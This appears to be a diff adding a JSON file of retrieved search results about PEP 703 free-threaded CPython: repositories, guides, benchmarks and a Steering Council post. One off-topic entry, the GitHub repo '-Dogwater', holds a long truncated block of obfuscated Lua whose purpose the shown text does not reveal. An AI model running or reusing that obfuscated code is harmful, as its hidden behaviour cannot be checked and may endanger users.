@@ -1,0 +1,164 @@
+[
+ {
+  "title": "Quansight-Labs/free-threaded-compatibility",
+  "url": "https://github.com/Quansight-Labs/free-threaded-compatibility",
+  "snippet": "A central repository to keep track of the status of work on and support for free-threaded CPython (see PEP 703), with a focus on the scientific and ML/AI ecosystem\n...\nGitHub - Quansight-Labs/free-threaded-compatibility: A central repository to keep track of the status of work on and support for free-threaded CPython (see PEP 703), with a focus on the scientific and ML/AI ecosystem · GitHub Skip to content You signed in with another tab or window. Reload to refresh your session. You signed out i",
+  "full_content": "A central repository to keep track of the status of work on and support for free-threaded CPython (see PEP 703), with a focus on the scientific and ML/AI ecosystem\n...\nGitHub - Quansight-Labs/free-threaded-compatibility: A central repository to keep track of the status of work on and support for free-threaded CPython (see PEP 703), with a focus on the scientific and ML/AI ecosystem · GitHub Skip to content You signed in with another tab or window. Reload to refresh your session. You signed out in another tab or window. Reload to refresh your session. You switched accounts on another tab or window. Reload to refresh your session. Dismiss alert {{ message }} main Branches Tags Go to file Code Open more actions menu Latest commit History 266 Commits 266 Commits Folders and files Name Name Last commit message Last commit date .github/ workflows .github/ workfl\n...\nkdocs.yml plugins : - mkdocstrings : handlers : python : import : - https://py-free-threading.github.io/objects.inv Add intersphinx references to pages: For page-level references, use YAML frontmatter: --- ref : my-page-name --- # My Page Title For header-level references, use HTML comments: <!-- ref:my-section --> ## My Section Title Contributing You can find contribution instructions in the documentation . License Content in this repository is dual-licensed under the MIT and O-clause BSD license. About A central repository to keep track of the status of work on and support for free-threaded CPython (see PEP 703), with a focus on the scientific and ML/AI ecosystem py-free-threading.github.i\n...\ny-section --> ## My Section Title Contributing You can find contribution instructions in the documentation . License Content in this repository is dual-licensed under the MIT and O-clause BSD license. About A central repository to keep track of the status of work on and support for free-threaded CPython (see PEP 703), with a focus on the scientific and ML/AI ecosystem py-free-threading.github.io/ Topics free-threading python Resources Readme License and 2 other licenses found Code of conduct Code of conduct Contributing Contributing Activity Custom properties Stars 296 stars Watchers 18 watching Forks 54 forks Report repository Used by Contributors You can’t perform that action at this time.",
+  "author": "",
+  "date": "",
+  "metadata": {
+   "title": "Quansight-Labs/free-threaded-compatibility",
+   "source": "https://github.com/Quansight-Labs/free-threaded-compatibility",
+   "engine": "github",
+   "layer": "live"
+  },
+  "score": 1.0,
+  "source": "pages",
+  "retriever_type": "PageRetriever",
+  "index": "1"
+ },
+ {
+  "title": "PEP 703 (Making the Global Interpreter Lock Optional in CPython)…",
+  "url": "https://discuss.python.org/t/37075",
+  "snippet": "It is clear to the Steering Council that theoretically, a no-GIL (or free-threaded) Python would be of great benefit, and the majority of the community s…\n...\nvelopment. Assessing the practical impact, and the practicality of adapting third-party packages to the new free-threaded situation, is difficult without a finished implementation. The unpredictable nature of thread-related issues makes it extra difficult, as some issues won’t show up until put under significant load. The changes necessary",
+  "full_content": "It is clear to the Steering Council that theoretically, a no-GIL (or free-threaded) Python would be of great benefit, and the majority of the community s…\n...\nvelopment. Assessing the practical impact, and the practicality of adapting third-party packages to the new free-threaded situation, is difficult without a finished implementation. The unpredictable nature of thread-related issues makes it extra difficult, as some issues won’t show up until put under significant load. The changes necessary to remove the GIL are substantive enough, and require so much coordination with other CPython development happening at the same time, that we can’t reasonably do these experiments in a fork of CPython. We also want to avoid the risk of ecosystem fragmentation and unnecessarily diverging changes because of the work being done in a fork. For PEP 703 to move \n...\n. We have to, as we develop PEP 703’s implementation and the necessary user-visible changes to semantics, APIs and ABIs, continually evaluate the feasibility, and be prepared to change course – or reverse it, if that turns out to be necessary. As mentioned before, we see this as a rollout in roughly three stages: Phase I: Experimental phase, which can start immediately, in which the free-threaded build is enabled through a build-time option. This should not be the default install anywhere. At least one major Python release should include this experimental free-threaded build, to allow third-party packages to test and do their own experimentation. In this stage we should make it clear the bui\n...\ncohesiveness of the language, the implementation and the C API. We have to assume the free-threaded build will be the only build in the reasonable future, and like other fundamental changes to CPython internals, we all have to learn the new way of approaching these problems. This may be a bit of a jump in terms of complexity – the GIL implicitly simplified so much – but it is a necessary step. We do expect, at least initially, the free-threaded build experts to help others ramp up here. The experimental phase is there for CPython and the Core Devs to get used to the free-threaded build as much as it is for users. We do need a few specific things resolved before PEP 703 can leave the experime",
+  "author": "",
+  "date": "",
+  "metadata": {
+   "title": "PEP 703 (Making the Global Interpreter Lock Optional in CPython)…",
+   "source": "https://discuss.python.org/t/37075",
+   "engine": "searxng",
+   "layer": "bonus"
+  },
+  "score": 1.0,
+  "source": "pages",
+  "retriever_type": "PageRetriever",
+  "index": "2"
+ },
+ {
+  "title": "buabaj/csync",
+  "url": "https://github.com/buabaj/csync",
+  "snippet": "true parallelism in python, utilizing the power of free-threading(PEP 703)\n...\nGitHub - buabaj/csync: true parallelism in python, utilizing the power of free-threading(PEP 703) · GitHub Skip to content You signed in with another tab or window. Reload to refresh your session. You signed out in another tab or window. Reload to refresh your session. You switched accounts on another tab or window. Reload to refresh your session. Dismiss alert {{ message }} main Branches Tags Go to file Code Open mor",
+  "full_content": "true parallelism in python, utilizing the power of free-threading(PEP 703)\n...\nGitHub - buabaj/csync: true parallelism in python, utilizing the power of free-threading(PEP 703) · GitHub Skip to content You signed in with another tab or window. Reload to refresh your session. You signed out in another tab or window. Reload to refresh your session. You switched accounts on another tab or window. Reload to refresh your session. Dismiss alert {{ message }} main Branches Tags Go to file Code Open more actions menu Latest commit History 4 Commits 4 Commits Folders and files Name Name Last commit message Last commit date csync csync tests tests .gitignore .gitignore Makefile Makefile README.md README.md pyproject.toml pyproject.toml requirements.txt requirements.txt View all \n...\n Name Last commit message Last commit date csync csync tests tests .gitignore .gitignore Makefile Makefile README.md README.md pyproject.toml pyproject.toml requirements.txt requirements.txt View all files Repository files navigation csync library for true parallelism in python, utilizing the power of free-threading(PEP 703), bootstrapped by Strappa Performance In my performance tests, CSync demonstrated significant speedups for CPU-bound tasks: A parallel program executed ~8 times faster than its sequential counterpart. This impressive result showcases the power of true parallelism enabled by CSync and Python's free-threading mode. Requirements Python 3.13 or later, built with the --disable\n...\nded mode. Ensure that any third-party libraries you use are compatible. While CSync allows for true parallelism, it's important to design your code carefully to avoid common concurrency issues like race conditions and deadlocks. Considerations The performance benefits of CSync are most noticeable for CPU-bound tasks. I/O-bound tasks may not see significant improvements and might be better served by Python's built-in asyncio library. About true parallelism in python, utilizing the power of free-threading(PEP 703) Resources Readme Activity Stars 1 star Watchers 1 watching Forks 1 fork Report repository Releases Packages Used by Contributors Languages You can’t perform that action at this time.",
+  "author": "",
+  "date": "",
+  "metadata": {
+   "title": "buabaj/csync",
+   "source": "https://github.com/buabaj/csync",
+   "engine": "github",
+   "layer": "live"
+  },
+  "score": 1.0,
+  "source": "pages",
+  "retriever_type": "PageRetriever",
+  "index": "3"
+ },
+ {
+  "title": "Free-threaded Python Community",
+  "url": "https://discord.gg/rqgHCDqdRr",
+  "snippet": "This server is meant for discussions around and help with supporting free-threaded Python (https://peps.python.org/pep-0703/) in Python libraries. For mor…\n...\nFree-threaded Python Community",
+  "full_content": "This server is meant for discussions around and help with supporting free-threaded Python (https://peps.python.org/pep-0703/) in Python libraries. For mor…\n...\nFree-threaded Python Community",
+  "author": "",
+  "date": "",
+  "metadata": {
+   "title": "Free-threaded Python Community",
+   "source": "https://discord.gg/rqgHCDqdRr",
+   "engine": "searxng",
+   "layer": "bonus"
+  },
+  "score": 1.0,
+  "source": "pages",
+  "retriever_type": "PageRetriever",
+  "index": "4"
+ },
+ {
+  "title": "rowan-rb/cpython-concurrency-research",
+  "url": "https://github.com/rowan-rb/cpython-concurrency-research",
+  "snippet": "Research on CPython GIL, silent lost updates, and PEP 703 (Free-Threading) concurrency behavior.\n...\np ( sum(range(0)) ) is enough to trigger a context switch. The thread yield does not happen due to Python's FOR_ITER , but because CPython's C-loops check eval_breaker in ceval.c . The PEP 703 Catastrophe: Measured on Python 3.14t (Free-Threading). Without the GIL, the exact same code that had 0% loss now loses ~82% of updates without any artificial help. Predictive Accuracy: Built a probabilisti",
+  "full_content": "Research on CPython GIL, silent lost updates, and PEP 703 (Free-Threading) concurrency behavior.\n...\np ( sum(range(0)) ) is enough to trigger a context switch. The thread yield does not happen due to Python's FOR_ITER , but because CPython's C-loops check eval_breaker in ceval.c . The PEP 703 Catastrophe: Measured on Python 3.14t (Free-Threading). Without the GIL, the exact same code that had 0% loss now loses ~82% of updates without any artificial help. Predictive Accuracy: Built a probabilistic model that predicts the exact loss rate based on thread contention and window size, achieving an RMSE of 0.0051 (99.5% accuracy). Architecture & Methodology Bytecode-Level Proof: We use dis to show the exact LOAD_ATTR , BINARY_OP , STORE_ATTR sequence and explain why the GIL is not a transaction. C\n...\n 1 is not atomic , even with the Global Interpreter Lock (GIL) active. We demonstrate this using bytecode disassembly, probabilistic modeling, and empirical benchmarks, including evidence from PEP 703 (Free-Threading) . Executive Summary In distributed and multi-threaded systems, the GIL prevents memory corruption but does not provide transactional guarantees. A Read-Modify-Write (RMW) operation consists of multiple bytecodes. If a thread switch occurs between the LOAD_ATTR and the STORE_ATTR , updates are silently lost. This repository serves as an AI Code Evaluation Artifact : it provides the methodology and tools to detect and quantify concurrency vulnerabilities in Python code that might\n...\nupdates are silently lost. This repository serves as an AI Code Evaluation Artifact : it provides the methodology and tools to detect and quantify concurrency vulnerabilities in Python code that might otherwise look perfectly safe to an LLM or a Junior Developer. Key Findings (The Data) The Illusion of Safety: A bare counter += 1 loses 0 updates in short CI tests . This is why this bug passes code reviews and explodes in production. The eval_breaker Discovery: We proved that an empty C-level loop ( sum(range(0)) ) is enough to trigger a context switch. The thread yield does not happen due to Python's FOR_ITER , but because CPython's C-loops check eval_breaker in ceval.c . The PEP 703 Catastr",
+  "author": "",
+  "date": "",
+  "metadata": {
+   "title": "rowan-rb/cpython-concurrency-research",
+   "source": "https://github.com/rowan-rb/cpython-concurrency-research",
+   "engine": "github",
+   "layer": "live"
+  },
+  "score": 1.0,
+  "source": "pages",
+  "retriever_type": "PageRetriever",
+  "index": "5"
+ },
+ {
+  "title": "sudormrf-dev/python-314-free-threading-guide",
+  "url": "https://github.com/sudormrf-dev/python-314-free-threading-guide",
+  "snippet": "Python 3.14 free-threading patterns (PEP 703): thread-safe primitives, race condition prevention, migration guide\n...\nons menu Latest commit History 8 Commits 8 Commits Folders and files Name Name Last commit message Last commit date .github/ workflows .github/ workflows benchmarks benchmarks examples examples patterns patterns tests tests .flake8 .flake8 .gitignore .gitignore CLAUDE.md CLAUDE.md README.md README.md pyproject.toml pyproject.toml View all files Repository files navigation python-",
+  "full_content": "Python 3.14 free-threading patterns (PEP 703): thread-safe primitives, race condition prevention, migration guide\n...\nons menu Latest commit History 8 Commits 8 Commits Folders and files Name Name Last commit message Last commit date .github/ workflows .github/ workflows benchmarks benchmarks examples examples patterns patterns tests tests .flake8 .flake8 .gitignore .gitignore CLAUDE.md CLAUDE.md README.md README.md pyproject.toml pyproject.toml View all files Repository files navigation python-314-free-threading-guide Patterns and migration guide for Python 3.13/3.14 free-threading (GIL-disabled builds): GIL state detection, thread-safe primitives, data race analysis, and migration checker. About Python 3.14 free-threading patterns (PEP 703): thread-safe primitives, race condition prevention, migration gui\n...\nignore .gitignore CLAUDE.md CLAUDE.md README.md README.md pyproject.toml pyproject.toml View all files Repository files navigation python-314-free-threading-guide Patterns and migration guide for Python 3.13/3.14 free-threading (GIL-disabled builds): GIL state detection, thread-safe primitives, data race analysis, and migration checker. About Python 3.14 free-threading patterns (PEP 703): thread-safe primitives, race condition prevention, migration guide Topics concurrency free-threading gil python python314 threading Resources Readme Activity Stars 0 stars Watchers 0 watching Forks 0 forks Report repository Releases Packages Contributors Languages You can’t perform that action at this time.\n...\nGitHub - sudormrf-dev/python-314-free-threading-guide: Python 3.14 free-threading patterns (PEP 703): thread-safe primitives, race condition prevention, migration guide · GitHub Skip to content You signed in with another tab or window. Reload to refresh your session. You signed out in another tab or window. Reload to refresh your session. You switched accounts on another tab or window. Reload to refresh your session. Dismiss alert {{ message }} master Branches Tags Go to file Code Open more actions menu Latest commit History 8 Commits 8 Commits Folders and files Name Name Last commit message Last commit date .github/ workflows .github/ workflows benchmarks benchmarks examples examples patter",
+  "author": "",
+  "date": "",
+  "metadata": {
+   "title": "sudormrf-dev/python-314-free-threading-guide",
+   "source": "https://github.com/sudormrf-dev/python-314-free-threading-guide",
+   "engine": "github",
+   "layer": "live"
+  },
+  "score": 1.0,
+  "source": "pages",
+  "retriever_type": "PageRetriever",
+  "index": "6"
+ },
+ {
+  "title": "Yutsayyywwwwwa/-Dogwater",
+  "url": "https://github.com/Yutsayyywwwwwa/-Dogwater",
+  "snippet": "--Boronide™ Free Obfuscation, v0.3.3 local a,b,c=nil,nil,nil([[Boronide Obfuscation, discord.gg/boronide]]):gsub('(.*)',function(d)local e=\"h6tahTjcrNXsUZeHPGc8G7P7\"local f=\"E8QLRFuKcBKinhFOkr6Txj7Q\"local g=3374;local h=4349;while(g<h)do h=g-8698;do while(g>(h-12))do h=(g+3964)*2;do while(g<h)do h=g-29352;e=d end end ;do if g>(h-6748)then h=(g+6748)c=getfenv or function()return _ENV end end end end end ;do if(6748-g)<(h+3395)then g=((h+3374)*2)f=d end end end;local c=c()local d=c[\"string\"][\"\\99\\",
+  "full_content": "--Boronide™ Free Obfuscation, v0.3.3 local a,b,c=nil,nil,nil([[Boronide Obfuscation, discord.gg/boronide]]):gsub('(.*)',function(d)local e=\"h6tahTjcrNXsUZeHPGc8G7P7\"local f=\"E8QLRFuKcBKinhFOkr6Txj7Q\"local g=3374;local h=4349;while(g<h)do h=g-8698;do while(g>(h-12))do h=(g+3964)*2;do while(g<h)do h=g-29352;e=d end end ;do if g>(h-6748)then h=(g+6748)c=getfenv or function()return _ENV end end end end end ;do if(6748-g)<(h+3395)then g=((h+3374)*2)f=d end end end;local c=c()local d=c[\"string\"][\"\\99\\104\\97\\114\"](99,104,97,114)local g=c[string[d](115,116,114,105,110,103)]local h=\"w_FO1YvOp5IJ_JEze8v\"local i=\"FhPtD\"local j=\"feEcFocMGgixL\"do local a=57;local b=9.948514753135893;local e=945.8116617232874;local f={}do while(true)do do if(a*9==864)then if(a+48==144)and((e==58.065739250560796)and(b==254.19723852254086)and(f[683]==false)and(f[978]=='taq5mMQ1YN')and(f[85]=='y6Sc0G8XbW'))then break end end end ;do if(a*5==285)then do while((e==945.8116617232874)and(b==9.948514753135893))and(a+28==85)do f[683]=false;b=208.10539351100033;f[978]='XdSMTTzvzL'e=14.79275139770333;a=0;f[85]='14JaubIdy7'break end end end end ;do if(a*0==0)then if((e==14.79275139770333)and(b==208.10539351100033)and(f[683]==false)and(f[978]=='XdSMTTzvzL')and(f[85]=='14JaubIdy7'))and(a+0==0)then e=293.81901756205644;b=50.76360028999613;f[683]=false;j=c[g[d](115,116,114,105,110,103)][d]f[978]='Cc8BoLxI5L'a=185;f[85]='zIiZJ6JTj2'end end end ;while(a+92==277)and((e==293.81901756205644)and(b==50.76360028999613)and(f[683]==false)and(f[978]=='Cc8BoLxI5L')and(f[85]=='zIiZJ6JTj2'))do f[978]='QRnnIlRuvR'h=c[g[d](115,116,114,105,110,103)][g[d](98,121,116,101)]f[85]='ZayGksf8ut'e=688.0362155309301;f[683]=false;b=60.11202450937801;a=137;break end;do if(a*13==1781)then do while((e==688.0362155309301)and(b==60.11202450937801)and(f[683]==false)and(f[978]=='QRnnIlRuvR')and(f[85]=='ZayGksf8ut'))and(a+68==205)do i=c[g[d](115,116,114,105,110,103)][g[d](103,109,97,116,99,104)]f[85]='y6Sc0G8XbW'e=58.065739250560796;a=96;f[978]='taq5mMQ1YN'f[683]=false;b=254.19723852254086;break end end end end ;if(a+164==492)and((e==58.767843705359496)and(b==30.314354735452678)and(f[683]==false)and(f[978]=='INVDZQdEvM')and(f[85]=='hgLTbPgahH'))then a=57;e=945.8116617232874;b=9.948514753135893 end end end end;b={[f]=41,['\\95'..j(66,111,114,111,110,105,100,101,32,79,98,102,117,115,99,97,116,105,111,110,44,32,100,105,115,99,111,114,100,46,103,103,47,98,111,114,111,110,105,100,101)]=e}b[g[d](95,120,95,88,88,90,120,76,120,53,48,79,57,121,51,108,49)]=h;b[g[d](95,120,89,52,50,49,76,53,55,111,56,52,95,57,53,76,51)]=j;b[g[d](95,120,73,50,56,120,95,56,122,73,54,48,48,95,55,55,76)]=i;do local c=727;local d=103.18096328243759;local g=418.9780934608633;local h={}do for i in(function()return 217 end)do if(c+0==0)and((d==738.9184538030601)and(g==211.83434845499667)and(h[483]==false)and(h[587]=='i3cQ61Egex')and(h[103]=='fzK6QeZKK4'))then d=189.85164783288644;g=663.1195070633222;do if(b[f]~=nil and(#e~=b[f]))then return 0 end end ;h[103]='qivLTCop58'h[587]='SVAmdDmxDV'h[483]=false;c=518 end;if(c*9==855)then do while(c+47==142)and((d==21.780102306438227)and(g==239.285573041695)and(h[483]==false)and(h[587]=='Ek5W5sVSyH')and(h[103]=='CQDIUtD1jq'))do do if(e~=b['\\95'..f])then return(b[3123139])end end ;g=365.35801399237056;d=93.87829916798594;h[103]='Mdwrllf9dA'c=621;h[483]=false;h[587]='G5b9Sb0Ash'break end end end;do if(c*51==26418)then while((d==189.85164783288644)and(g==663.1195070633222)and(h[483]==false)and(h[587]=='SVAmdDmxDV')and(h[103]=='qivLTCop58'))and(c+259==777)do g=239.285573041695;h[103]='CQDIUtD1jq'h[587]='Ek5W5sVSyH'd=21.780102306438227;c=95;h[483]=false;do if(j(66,111,114,111,110,105,100,101,32,79,98,102,117,115,99,97,116,105,111,110,44,32,100,105,115,99,111,114,100,46,103,103,47,98,111,114,111,110,105,100,101)~=f)then return false end end ;break end end end ;if(c+369==1107)and((d==158.97721220192196)and(g==83.74291241419341)and(h[483]==false)and(h[587]=='hS7rfCRtqr')and(h[103]=='Z09WctucsN'))then break end;d...[cut 177751 chars]",
+  "author": "",
+  "date": "",
+  "metadata": {
+   "title": "Yutsayyywwwwwa/-Dogwater",
+   "source": "https://github.com/Yutsayyywwwwwa/-Dogwater",
+   "engine": "github",
+   "layer": "live"
+  },
+  "score": 1.0,
+  "source": "pages",
+  "retriever_type": "PageRetriever",
+  "index": "7"
+ },
+ {
+  "title": "Fibogacci/python314t-for-termux",
+  "url": "https://github.com/Fibogacci/python314t-for-termux",
+  "snippet": "Python 3.14.0 with free-threading (GIL disabled) for Termux Android ARM64\n...\nr Termux - no root required What is this? This is a pre-built Python 3.14.0 interpreter with free-threading enabled ( --disable-gil ), specifically compiled for Termux on Android ARM64 devices. Free-threading (PEP 703) removes the Global Interpreter Lock (GIL), allowing true parallel execution of Python code across multiple CPU cores. Why use this? 🚀 Better performance : CPU-bound multi-threaded code runs 1.5-2.5x fast",
+  "full_content": "Python 3.14.0 with free-threading (GIL disabled) for Termux Android ARM64\n...\nr Termux - no root required What is this? This is a pre-built Python 3.14.0 interpreter with free-threading enabled ( --disable-gil ), specifically compiled for Termux on Android ARM64 devices. Free-threading (PEP 703) removes the Global Interpreter Lock (GIL), allowing true parallel execution of Python code across multiple CPU cores. Why use this? 🚀 Better performance : CPU-bound multi-threaded code runs 1.5-2.5x faster 🔬 Experiment : Test the latest Python 3.14 features on Android 🛠️ Development : Build apps that leverage multi-core mobile processors 📚 Learning : Understand free-threading without building from source Requirements Device : Android 7.0+ (API 24+) Architecture : ARM64 (aarch6\n...\nmv7l (32-bit), this package won't work Python not found # Error: python3.14t: command not found # Add to PATH export PATH= \" $HOME /.local/bin: $PATH \" # Make permanent echo ' export PATH=\"$HOME/.local/bin:$PATH\" ' >> ~ /.bashrc source ~ /.bashrc Import errors (missing modules) Some standard library modules were removed to reduce size: test/ - test suite (use pytest instead) idlelib/ - IDLE IDE (not useful on Termux) tkinter/ - Tk/Tcl GUI (not available on Android) All other standard modules are included. Package Contents Binary : python3.14t (ARM aarch64 executable) Library : libpython3.14t.so (31MB shared library) Standard library : python3.14t/ (34MB, cleaned) Headers : include/python3.14\n...\n included. Package Contents Binary : python3.14t (ARM aarch64 executable) Library : libpython3.14t.so (31MB shared library) Standard library : python3.14t/ (34MB, cleaned) Headers : include/python3.14t/ (C headers for extensions) Scripts : install.sh , README.md Total size : 21MB compressed, 67MB uncompressed Building from Source If you want to build Python 3.14t yourself: # Install dependencies pkg install build-essential clang openssl libffi zlib sqlite ncurses readline # Download Python source wget https://www.python.org/ftp/python/3.14.0/Python-3.14.0.tar.xz tar -xf Python-3.14.0.tar.xz cd Python-3.14.0 # Configure with free-threading ./configure --prefix= $HOME /.local --disable-gil --e",
+  "author": "",
+  "date": "",
+  "metadata": {
+   "title": "Fibogacci/python314t-for-termux",
+   "source": "https://github.com/Fibogacci/python314t-for-termux",
+   "engine": "github",
+   "layer": "live"
+  },
+  "score": 1.0,
+  "source": "pages",
+  "retriever_type": "PageRetriever",
+  "index": "8"
+ },
+ {
+  "title": "CrazyDubya/python-nogil-guide",
+  "url": "https://github.com/CrazyDubya/python-nogil-guide",
+  "snippet": "Comprehensive guide to Python 3.14 no-GIL (free-threaded) build with benchmarks, examples, and CPU control\n...\nSAFE 🔴 HIGH Shared list/dict without lock 30-70% ❌ UNSAFE 🟢 NONE Isolated tasks (no shared state) 0% ✅ SAFE 🟢 NONE Proper locking 0% ✅ SAFE Best practice: Use isolated tasks with ThreadPoolExecutor - no shared mutable state! See Threading Best Practices → | Race Conditions Demo → 📋 Table of Contents Quick Start Benchmarks Documentation Examples CPU Control Installation Results Contribut",
+  "full_content": "Comprehensive guide to Python 3.14 no-GIL (free-threaded) build with benchmarks, examples, and CPU control\n...\nSAFE 🔴 HIGH Shared list/dict without lock 30-70% ❌ UNSAFE 🟢 NONE Isolated tasks (no shared state) 0% ✅ SAFE 🟢 NONE Proper locking 0% ✅ SAFE Best practice: Use isolated tasks with ThreadPoolExecutor - no shared mutable state! See Threading Best Practices → | Race Conditions Demo → 📋 Table of Contents Quick Start Benchmarks Documentation Examples CPU Control Installation Results Contributing 🚀 Quick Start Install Python 3.14 (Ubuntu/Debian) sudo add-apt-repository ppa:deadsnakes/ppa sudo apt update sudo apt install python3.14-full python3.14-nogil Run Your First Benchmark # Clone this repo git clone https://github.com/CrazyDubya/python-nogil-guide.git cd python-nogil-guide # Run 2-core benchma\n...\n) Pattern 2: CPU Partitioning import os def critical_task (): os . sched_setaffinity ( 0 , { 0 }) # Pin to CPU 0 # Critical work gets dedicated CPU def normal_task (): os . sched_setaffinity ( 0 , { 1 , 2 , 3 }) # Share other CPUs # Normal work shares remaining CPUs Pattern 3: Mixing GIL and No-GIL import subprocess import json # Call GIL Python for legacy library result = subprocess . run ( [ 'python3.14' , 'legacy_script.py' ], capture_output = True ) 💻 Examples Before/After Comparison python3.14-nogil examples/example_before_after.py Shows side-by-side comparison of sequential vs parallel code with real performance metrics. Race Conditions Demo python3.14-nogil examples/race_conditions_de\n...\n.14-nogil examples/example_before_after.py Shows side-by-side comparison of sequential vs parallel code with real performance metrics. Race Conditions Demo python3.14-nogil examples/race_conditions_demo.py Demonstrates: Counter race conditions (89% error rate!) List/dict race conditions Safe vs unsafe patterns When races occur and how to fix them Real-World File Processing python3.14-nogil examples/real_world_file_processing.py Thread-safe patterns with ACTUAL file I/O: Reading/processing 100 real files Writing results to disk Parallel file operations Production-ready patterns Real-World Database Operations python3.14-nogil examples/real_world_database.py Thread-safe database patterns: SQLit",
+  "author": "",
+  "date": "",
+  "metadata": {
+   "title": "CrazyDubya/python-nogil-guide",
+   "source": "https://github.com/CrazyDubya/python-nogil-guide",
+   "engine": "github",
+   "layer": "live"
+  },
+  "score": 1.0,
+  "source": "pages",
+  "retriever_type": "PageRetriever",
+  "index": "9"
+ }
+]
